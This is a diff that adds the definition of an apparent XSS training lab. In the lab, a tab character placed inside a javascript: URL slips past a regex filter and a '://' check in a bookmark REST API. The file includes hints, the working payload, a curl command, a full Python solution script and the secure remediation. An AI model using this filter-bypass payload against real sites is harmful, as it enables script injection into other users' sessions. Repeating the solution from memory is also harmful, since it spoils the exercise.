@@ -1,0 +1,215 @@
+id: rest-bookmark-scheme-tab
+order: 59
+title: A bookmark scheme check and the URL parser
+category: rest-api
+technique: dom
+api: rest
+api_entry:
+  type: REST API
+  endpoint: /api/v2
+  docs: /api/v2/openapi.json
+difficulty: very-hard
+summary: The workspace's shared bookmarks are drawn by the page script from the REST API; the page only offers a few preset links.
+description: |
+  **Bookmarks** lists the links the whole workspace uses. The page only lets you add one of a few preset tools;
+  scripts add their own links through the REST API. The edge rules and the API both look at each link before it is
+  stored, and the page script draws the list from the API.
+
+  Make script run when **Priya Shah** opens **Bookmarks** (`/bookmarks`) and follows the newest link.
+application:
+  feature: Bookmarks (shared links)
+  route: /bookmarks
+  method: POST /api/v2/bookmarks (store) → GET /api/v2/bookmarks (page script) → a.href
+vulnerable_input:
+  source: JSON body of POST /api/v2/bookmarks
+  name: url
+output_context: href of a link created by the page script (followed by the victim)
+sink: bookmarkLink() in src/client/pages/bookmarks.js — a.href = b.url
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-184
+    name: Incomplete List of Disallowed Inputs
+  - id: CWE-20
+    name: Improper Input Validation
+learning_objectives:
+- Compare a string check with the WHATWG URL parser's view of the same string.
+- Use characters the URL parser drops to split a blocked scheme.
+- 'Keep a javascript: URL valid when the check demands "://".'
+prerequisites:
+- Completed "Case-sensitive URL scheme filter on the profile website".
+- Completed "DOM XSS from task labels in the REST API's JSON".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens on /bookmarks after Priya follows the newest bookmark.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/bookmarks$
+  victim_steps:
+  - login: victim
+  - goto: /bookmarks
+  - click: '#bookmark-list a.bookmark-link'
+  - wait: 1500
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset rest-bookmark-scheme-tab). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "rest-bookmark-scheme-tab", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/api/rest-workspace.js
+  - services/app/src/client/pages/bookmarks.js
+  region: lab:rest-bookmark-scheme-tab
+  vulnerable: The API accepts any URL that contains "://" (after an edge rule that looks for the text "javascript:"); the page assigns it to a.href as it is.
+  secure: 'The API parses the URL like the browser and keeps only http(s) URLs, as parsed; the page links only URLs whose parsed protocol is http: or https:.'
+  secure_reference: services/app/src/api/rest-workspace.js and services/app/src/client/pages/bookmarks.js (#region lab:rest-bookmark-scheme-tab, secure branches)
+  data_flow:
+  - 'Source: POST /api/v2/bookmarks {"url": "java\tscript://%0aalert(…)"} (JSON \t is a tab)'
+  - 'Filter 1: edge URL rule /(javascript|vbscript|data):/i on the decoded string — the tab splits the word'
+  - 'Filter 2: API check url.includes("://") — satisfied by the // that starts a JavaScript comment'
+  - 'Storage: bookmarks.url (with the tab)'
+  - 'Sink: page script a.href = url — the URL parser removes tabs and newlines, so the link is javascript://%0aalert(…); %0a ends the comment'
+  root_cause: |
+    The checks looked at the string, the browser acts on the parsed URL. The WHATWG URL parser removes ASCII tab and
+    newline anywhere in the input, so a check on the raw text and the browser disagree about the scheme.
+  remediation: |
+    Parse URLs with the same parser the browser uses (new URL()) and allow-list the parsed protocol, on the server and
+    in the page script. Store and output the parsed URL, not the input.
+hints:
+- Which characters does the browser quietly remove when it parses a URL? The URL standard lists them.
+- 'The rules look for a word; the API looks for "://". Can one string satisfy both and still be a javascript: URL?'
+- 'In a javascript: URL, // starts a comment. An encoded newline ends it.'
+solution:
+  payload: '{"title":"Carrier rate cards","url":"java\tscript://%0aalert(document.domain)"}'
+  walkthrough: |
+    1. The page only posts presets. Read `GET /api/v2/bookmarks` and the `Bookmark` schema in `/api/v2/openapi.json`:
+       `url` is "an absolute URL", at most 200 characters.
+    2. Probe: `javascript:alert(1)` → `403 request_blocked` (edge), `https:example` → `422 url must be an absolute
+       URL` (the check wants `://`), `javascript://x` → `403`.
+    3. The browser's URL parser drops ASCII tab and newline anywhere in a URL. Send a tab inside the scheme (JSON
+       `\t`) and keep `://` by starting a JavaScript comment that `%0a` ends:
+       ```
+       curl -X POST http://localhost:8280/api/v2/bookmarks -H "Authorization: Bearer $KEY" \
+         -H "Content-Type: application/json" \
+         -d '{"title":"Carrier rate cards","url":"java\tscript://%0aalert(document.domain)"}'
+       ```
+       → `201`. The page script assigns the URL to `a.href`; the parsed link is `javascript://%0aalert(document.domain)`.
+    4. Open Bookmarks and follow the newest link: the dialog opens on `/bookmarks`. Run the victim simulation.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """A bookmark scheme check and the URL parser: solution script."""
+    LAB = 'rest-bookmark-scheme-tab'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+    launch()
+    alex = sign_in('alex.rivera')
+
+    step('A javascript: URL is blocked by the edge rules; a URL without :// is refused by the API.')
+    for url in ['javascript://%0aalert(document.domain)', 'https:example']:
+        status, _, body = alex.json('POST', '/api/v2/bookmarks', {'title': 'Probe', 'url': url})
+        print('  ', status, body['error']['code'], repr(url))
+
+    step('A tab inside the scheme: the rules and the check see "java\\tscript://", the browser drops the tab.')
+    url = 'java\tscript://%0aalert(document.domain)'
+    status, _, body = alex.json('POST', '/api/v2/bookmarks', {'title': 'Carrier rate cards', 'url': url})
+    print('  ', status, 'stored url:', repr(body['data']['url']))
+
+    step('Priya opens Bookmarks and follows the newest link.')
+    sys.exit(0 if run_victim() else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /bookmarks
+  - api:
+      method: POST
+      path: /api/v2/bookmarks
+      json:
+        title: Carrier rate cards
+        url: "java\tscript://%0aalert(document.domain)"
